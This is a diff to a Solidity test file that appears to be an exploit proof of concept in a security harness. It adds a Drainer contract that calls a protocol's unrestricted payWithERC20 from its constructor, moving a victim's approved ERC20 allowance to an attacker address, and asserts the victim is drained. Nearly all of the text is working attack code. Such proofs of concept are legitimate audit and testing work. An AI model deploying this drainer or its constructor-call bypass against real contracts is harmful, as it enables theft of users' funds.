@@ -2,36 +2,51 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
-import "../MockERC20.sol";
+
+contract Drainer_260_L07_r1 {
+    constructor(address blueprint, address token, address victim, address to, uint256 amount) {
+        (bool ok,) = blueprint.call(
+            abi.encodeWithSignature(
+                "payWithERC20(address,uint256,address,address)",
+                token,
+                amount,
+                victim,
+                to
+            )
+        );
+        require(ok, "drain failed");
+    }
+}
 
 contract Exploit_260_L07_r1 is ExhibitHarness {
     function exploit() internal override {
-        address victim = address(0xBEEF);
-        address attacker = address(0xCAFE);
-
-        // Normal protocol setup: enable the payment token and set the create-agent cost.
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 1000);
-
-        // Victim has funds and approves the protocol for the exact normal fee amount.
-        mockToken.mint(victim, 1000);
-        vm.prank(victim);
-        mockToken.approve(address(blueprint), 1000);
-
-        // Register watched accounts/token before the attack moves funds.
-        _victim(victim);
-        _attacker(attacker);
-        _protocol(address(blueprint));
-        _measureToken(address(mockToken));
-
-        // Attacker abuses the unrestricted public payWithERC20 to pull the victim's allowance.
-        vm.prank(attacker);
-        blueprint.payWithERC20(address(mockToken), 1000, victim, attacker);
-
-        // Harmful outcome: victim loses the full approved amount, attacker gains it.
-        assertEq(mockToken.balanceOf(victim), 0, "victim not drained");
-        assertEq(mockToken.balanceOf(attacker), 1000, "attacker did not gain tokens");
-
         _impact("token_decimals", 18);
+
+        address victim = address(0xCAFE);
+        address attackerEOA = vm.addr(0xB0B);
+        uint256 amount = 1000e18;
+
+        // Normal protocol setup: admin enables the payment token and sets the create-agent cost.
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), amount);
+
+        // Victim funds and approves the protocol for the normal create-agent cost.
+        mockToken.mint(victim, amount);
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), amount);
+
+        // Register watched accounts before the attack transfer.
+        _victim(victim);
+        _attacker(attackerEOA);
+        _protocol(address(blueprint));
+
+        uint256 victimBefore = mockToken.balanceOf(victim);
+        uint256 attackerBefore = mockToken.balanceOf(attackerEOA);
+
+        // Attacker contract calls payWithERC20 from its constructor, before code exists at its address.
+        new Drainer_260_L07_r1(address(blueprint), address(mockToken), victim, attackerEOA, amount);
+
+        assertEq(mockToken.balanceOf(victim), victimBefore - amount, "victim not drained");
+        assertEq(mockToken.balanceOf(attackerEOA), attackerBefore + amount, "attacker not paid");
     }
 }
